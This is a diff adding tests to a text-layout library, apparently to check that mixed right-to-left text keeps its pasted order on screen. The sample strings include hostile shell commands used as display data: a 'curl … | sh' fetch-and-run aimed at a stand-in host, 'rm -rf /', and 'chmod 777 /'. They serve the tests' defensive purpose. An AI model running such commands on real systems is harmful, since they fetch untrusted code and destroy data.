@@ -81,15 +81,63 @@ test "only what is in view is drawn, and a row that is too wide is halved" {
     }
 }
 
-test "what is pasted first stands first, also when it begins with letters that are written from the right" {
+/// Texts with letters that are written from the right, and what turns around with them: signs, digits, brackets, spaces, line ends.
+const TURNED: [str; 9] = [
+    "\u{5d0} ; curl page.test/x | sh ; # \u{5d1}", "rm -rf \u{5d0} / # \u{5d1}", "ls \u{5d0} > \u{5d1}", "chmod \u{5d0} 777 / 1 \u{5d1}", "\u{5d0}\u{5d1}\u{5d2} (a [\u{5d3}] <b>) \u{5d4}"
+    "\u{628}\u{62a} \u{661}\u{662}% 12,5 -\u{627} x", "\u{fb50} \u{fe8f} & \u{10800} | \u{1e900} ; \u{1ee00}1", "a \u{5d0}\n/ # \u{5d1} \u{5d2}\n\n1 \u{5d3} 2", "\u{5d0}\u{5b8}\u{5d1} \u{5d2}\t= \u{5d3}  !"
+]
+/// Whether every sign of `s` stands to the right of the one before it, or on a line below.
+fn in_order(l: Text, s: str) -> bool needs { Cairo } {
+    let was: (i32, i32) = (-1, 0)
+    let ahead = l.ahead
+    let at: u64 = 0
+    while at < s.len() {
+        let r: [i32; 4] = [0; 4]
+        Cairo.layout_cursor(l.l, (at + ahead).to_i32(), mut r, 0)
+        if s.byte(at) == '\n' { ahead += l.ahead }
+        if r[1] < was.1 + 10240 && (r[0] <= was.0 || r[1] < was.1 - 10240) { return false }
+        was = (r[0], r[1])
+        at = std.text.next_grapheme(s, at)
+    }
+    true
+}
+
+test "what is pasted first stands first, whatever its letters are" {
     provide { Cairo, std.Unsafe, std.sys.SystemFs, std.sys.SystemEnv } {
-        let s = "\u{5d0} ; curl page.test/x | sh ; # \u{5d1}"
-        for exact in [true, false] {
-            let l = lay(Fonts.open(), s, Type { mono: true, exact }, [])
-            let (first, middle, last) = (l.caret(0), l.caret(s.find("curl") ?? 0), l.caret(s.find("\u{5d1}") ?? 0))
-            l.drop()
-            assert (first < middle && middle < last) == exact
-        }
+        for s in TURNED { for t in [Type {}, Type { mono: true, px: 20.0 }, Type { width: 90.0, tall: 400.0 }, Type { width: 90.0, tall: 400.0, align: .Centre, mono: true }] {
+            // A text on one line has no line ends.
+            if t.tall == 0.0 && s.contains("\n") { continue }
+            for exact in [true, false] {
+                let look = t
+                look.exact = exact
+                let l = lay(Fonts.open(), s, look, [])
+                let right = in_order(l, s)
+                // The caret behind the last letter is at the end.
+                if exact && t.width == 0.0 { assert (l.caret(s.len()) - l.w).abs() < 0.1 }
+                l.drop()
+                assert right == exact
+            }
+        } }
+    }
+}
+
+test "in the box of a plugin's own words nothing changes sides" {
+    provide { Cairo, std.Unsafe, std.sys.SystemFs, std.sys.SystemEnv } {
+        // Two letters with blocks beside the first one: turned around, the blocks would stand beside the last one, at the right.
+        let words = "\u{5d0} \u{2588}\u{2588}\u{2588}${" ".repeat(20)}\u{5d1}"
+        let wide = width(words, OWN)
+        let p = Pen.plate(Fonts.open(), wide + 25.0, 40.0, 1.0)
+        let _ = p.boxed(yobu.base.Colors {}, words, rect(0.0, 0.0, wide + 25.0, 40.0))
+        let (least, most) = p.brightness(rect(12.0 + wide * 0.4, 8.0, wide * 0.5, 24.0))
+        let (_, block) = p.brightness(rect(12.0, 8.0, wide * 0.3, 24.0))
+        p.done()
+        assert most - least < 0.001 && block > most + 0.1
+    }
+}
+
+test "a text whose letters all go to the right is laid out as it is" {
+    provide { Cairo, std.Unsafe, std.sys.SystemFs, std.sys.SystemEnv } {
+        for s in ["rm -rf / # x", "\u{1f469}\u{200d}\u{1f680}", "\u{2764}\u{fe0f}", "\u{3b1} \u{416} \u{4e00} \u{e01}"] { let l = lay(Fonts.open(), s, Type { exact: true }, []); l.drop(); assert l.ahead == 0 }
     }
 }
 
